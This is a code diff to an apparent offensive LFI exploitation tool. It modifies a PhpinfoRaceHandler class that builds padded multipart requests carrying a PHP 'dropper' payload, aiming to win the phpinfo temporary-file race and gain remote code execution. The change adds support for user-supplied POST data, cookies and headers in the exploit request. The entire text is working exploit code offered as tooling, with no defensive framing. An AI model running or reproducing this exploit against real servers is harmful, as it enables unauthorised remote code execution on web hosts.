@@ -957,8 +957,11 @@ class PhpinfoRaceHandler(BaseRceHandler):
                 f'?>')
 
             parsed = ParsedURL(cfg.phpinfo)
+            raw = cfg.phpinfo_req
+            extra_post = raw.get('data', '') if raw else ''
             boundary = f'BTteaLFI{random_string()}'
-            body = rc._build_phpinfo_multipart(boundary, dropper)
+            body = rc._build_phpinfo_multipart(
+                boundary, dropper, extra_post)
             body_bytes = body.encode()
 
             uri = parsed.uri
@@ -968,10 +971,19 @@ class PhpinfoRaceHandler(BaseRceHandler):
             pad = 'A' * rc.HEADER_PADDING
 
             cookie_line = f'PHPSESSID=bttealfi; pad={pad}'
-            if cfg.target.cookie:
+            if raw and raw.get('cookie'):
+                cookie_line = f'{raw["cookie"]}; {cookie_line}'
+            elif cfg.target.cookie:
                 cookie_line = f'{cfg.target.cookie}; {cookie_line}'
 
             extra_hdrs = ''
+            if raw:
+                for k, v in raw.get('headers', {}).items():
+                    lk = k.lower()
+                    if lk in ('content-type', 'content-length',
+                               'host', 'cookie', 'connection'):
+                        continue
+                    extra_hdrs += f"{k}: {v}\r\n"
             for i in range(rc.EXTRA_HEADERS):
                 extra_hdrs += f"X-Pad-{i}: {pad}\r\n"
 
